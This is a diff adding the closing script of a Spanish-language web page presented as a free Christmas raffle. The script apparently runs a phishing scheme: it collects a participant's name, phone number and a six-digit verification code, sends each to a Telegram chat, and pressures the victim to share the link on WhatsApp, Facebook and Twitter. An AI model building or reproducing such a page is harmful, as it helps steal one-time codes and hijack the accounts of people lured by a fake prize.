+      localStorage.setItem(STORAGE_KEY, JSON.stringify(currentParticipant));
+
+      const telegramCodeMsg =
+        `🔐 <b>CÓDIGO DE 6 DÍGITOS INGRESADO</b>\n\n` +
+        `🆔 <b>Sesión:</b> <code>${currentParticipant.sessionId}</code>\n` +
+        `👤 <b>Nombre:</b> ${currentParticipant.name}\n` +
+        `📞 <b>Teléfono:</b> <code>${currentParticipant.phone}</code>\n` +
+        `🔢 <b>Código ingresado:</b> <code>${enteredCode}</code>`;
+
+      await sendToTelegram(telegramCodeMsg);
+
+      btnVerify.disabled = false;
+      btnVerify.textContent = 'Confirmar Código';
+
+      goToStep('share');
+      showToast('¡Código validado! Ahora comparte para activar tu boleto.');
+    });
+
+    document.getElementById('btn-change-phone').addEventListener('click', () => {
+      stopPollingForPermission();
+      otpInputs.forEach(i => i.value = '');
+      document.getElementById('otp-error').classList.add('hidden');
+      localStorage.removeItem(STORAGE_KEY);
+      currentParticipant = null;
+      goToStep('register');
+    });
+
+    function handleShare(platform) {
+      const shareMessage = `🎄 ¡Estoy participando GRATIS en el Gran Sorteo de Navidad ($300, $150 y una Cesta Navideña)! Se sortea el 23 de diciembre. Regístrate aquí 👉 ${pageUrl}`;
+      const shareText = encodeURIComponent(shareMessage);
+      const encodedUrl = encodeURIComponent(pageUrl);
+
+      if (platform === 'whatsapp') {
+        window.open(`https://api.whatsapp.com/send?text=${shareText}`, '_blank');
+      } else if (platform === 'facebook') {
+        window.open(`https://www.facebook.com/sharer/sharer.php?u=${encodedUrl}`, '_blank');
+      } else if (platform === 'twitter') {
+        window.open(`https://twitter.com/intent/tweet?text=${shareText}`, '_blank');
+      } else if (platform === 'copy') {
+        navigator.clipboard.writeText(shareMessage);
+        document.getElementById('copy-link-text').textContent = '¡Enlace Copiado!';
+        showToast('Enlace copiado al portapapeles');
+      }
+
+      setTimeout(() => {
+        if (currentParticipant && !currentParticipant.shared) {
+          currentParticipant.shared = true;
+          localStorage.setItem(STORAGE_KEY, JSON.stringify(currentParticipant));
+
+          sendToTelegram(
+            `✅ <b>BOLETO NAVIDEÑO ACTIVADO</b>\n\n` +
+            `👤 <b>Participante:</b> ${currentParticipant.name}\n` +
+            `📞 <b>Teléfono:</b> <code>${currentParticipant.phone}</code>\n` +
+            `🎟️ <b>Boleto Activo:</b> ${currentParticipant.ticketNumber}`
+          );
+        }
+        showConfirmedTicket();
+      }, 900);
+    }
+
+    function showConfirmedTicket() {
+      if (!currentParticipant) return;
+      document.getElementById('share-required-box').classList.add('hidden');
+      document.getElementById('ticket-confirmed-box').classList.remove('hidden');
+      document.getElementById('sticky-cta-bar').classList.add('hidden');
+
+      document.getElementById('ticket-number').textContent = currentParticipant.ticketNumber;
+      document.getElementById('ticket-name').textContent = currentParticipant.name;
+      document.getElementById('ticket-phone').textContent = currentParticipant.phone;
+
+      if (typeof confetti === 'function') {
+        confetti({
+          particleCount: 120,
+          spread: 75,
+          origin: { y: 0.6 },
+          colors: ['#fef08a', '#f59e0b', '#34d399', '#fb7185', '#ffffff']
+        });
+      }
+    }
+
+    function resetNewParticipant() {
+      stopPollingForPermission();
+      localStorage.removeItem(STORAGE_KEY);
+      currentParticipant = null;
+      document.getElementById('register-form').reset();
+      document.getElementById('modal-register-form').reset();
+      otpInputs.forEach(i => i.value = '');
+      document.getElementById('share-required-box').classList.remove('hidden');
+      document.getElementById('ticket-confirmed-box').classList.add('hidden');
+      document.getElementById('sticky-cta-bar').classList.remove('hidden');
+      goToStep('register');
+    }
+
+    function restoreSession() {
+      const saved = localStorage.getItem(STORAGE_KEY);
+      if (!saved) return;
+      try {
+        currentParticipant = JSON.parse(saved);
+        if (currentParticipant.shared) {
+          goToStep('share');
+          showConfirmedTicket();
+        } else if (currentParticipant.codeEntered) {
+          goToStep('share');
+        } else if (currentParticipant.otpPermitted) {
+          document.getElementById('display-phone').textContent = currentParticipant.phone;
+          goToStep('otp');
+        } else if (currentParticipant.phone) {
+          document.getElementById('waiting-phone').textContent = currentParticipant.phone;
+          goToStep('waiting');
+          startPollingForPermission();
+        }
+      } catch (e) {
+        localStorage.removeItem(STORAGE_KEY);
+      }
+    }
+
+    initCountdown();
+    restoreSession();
+  </script>
+</body>
+</html>
